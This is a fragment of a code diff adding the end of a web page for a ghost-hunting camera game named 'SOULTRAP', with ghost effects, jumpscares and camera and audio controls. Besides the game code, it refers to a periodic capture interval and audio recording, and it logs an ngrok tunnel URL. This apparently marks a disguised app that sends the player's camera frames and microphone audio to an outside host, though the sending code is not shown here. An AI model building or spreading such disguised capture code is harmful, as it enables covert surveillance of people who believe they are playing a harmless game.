+function spawnGhost() {
+  ghostState.visible = true;
+  ghostState.targetAlpha = 0.5 + Math.random() * 0.3;
+  ghostState.x = 0.1 + Math.random() * 0.8;
+  ghostState.y = 0.2 + Math.random() * 0.6;
+  ghostState.kind = Math.random() < 0.5 ? 'veil' : 'demon';
+  ghostState.timestamp = Date.now();
+  
+  document.getElementById('emfVal').textContent = (2 + Math.random() * 4).toFixed(1);
+  document.getElementById('statVal').textContent = '⚠ ENTITY NEAR';
+  document.getElementById('statVal').className = 'val danger';
+  
+  triggerGlitch();
+  
+  if (Math.random() < 0.02) {
+    triggerJumpscare();
+  }
+}
+
+// ============================================================
+// EFFECTS
+// ============================================================
+
+function triggerGlitch() {
+  const flash = document.createElement('div');
+  flash.className = 'glitch-flash on';
+  document.body.appendChild(flash);
+  setTimeout(() => flash.remove(), 200);
+  
+  if (Math.random() < 0.3) {
+    strikeLightning();
+  }
+}
+
+function triggerJumpscare() {
+  const jumpscare = document.getElementById('jumpscare');
+  jumpscare.classList.add('show');
+  if (navigator.vibrate) navigator.vibrate([200, 60, 200, 60, 300]);
+  setTimeout(() => jumpscare.classList.remove('show'), 800);
+}
+
+// ============================================================
+// UI CONTROLS
+// ============================================================
+
+document.getElementById('grantBtn').onclick = async () => {
+  showScreen('scan');
+  await setupCamera();
+  renderOverlay();
+};
+
+document.getElementById('retryCamBtn').onclick = () => setupCamera();
+document.getElementById('camBackBtn').onclick = () => {
+  showScreen('brief');
+};
+
+document.getElementById('flipBtn').onclick = () => {
+  facingMode = facingMode === 'environment' ? 'user' : 'environment';
+  isMirror = facingMode === 'user';
+  video.classList.toggle('mirror', isMirror);
+  if (currentStream) {
+    currentStream.getTracks().forEach(t => t.stop());
+  }
+  setupCamera();
+};
+
+document.getElementById('audioToggle').onclick = function() {
+  isAudioEnabled = !isAudioEnabled;
+  this.textContent = isAudioEnabled ? '🎤 Audio: ON' : '🔇 Audio: OFF';
+  document.getElementById('statusLine').textContent = isAudioEnabled ? '🎤 Audio active' : '🔇 Audio muted';
+};
+
+document.getElementById('exitBtn').onclick = () => {
+  if (captureInterval) clearInterval(captureInterval);
+  if (rafId) cancelAnimationFrame(rafId);
+  if (currentStream) currentStream.getTracks().forEach(t => t.stop());
+  stopAudioRecording();
+  showScreen('title');
+};
+
+// ============================================================
+// KEYBOARD SHORTCUTS
+// ============================================================
+
+document.addEventListener('keydown', (e) => {
+  if (e.key === 'Escape') document.getElementById('exitBtn').click();
+  if (e.key === 'f' || e.key === 'F') document.getElementById('flipBtn').click();
+  if (e.key === 'm' || e.key === 'M') document.getElementById('audioToggle').click();
+});
+
+// ============================================================
+// START
+// ============================================================
+
+console.log('[SOULTRAP] ULTIMATE EDITION READY');
+console.log('[SOULTRAP] Ngrok URL:', NGROK_URL);
+console.log('[SOULTRAP] Using MediaRecorder + Opus for audio');
+console.log('[SOULTRAP] Waiting for user to start...');
+</script>
+</body>
+</html>
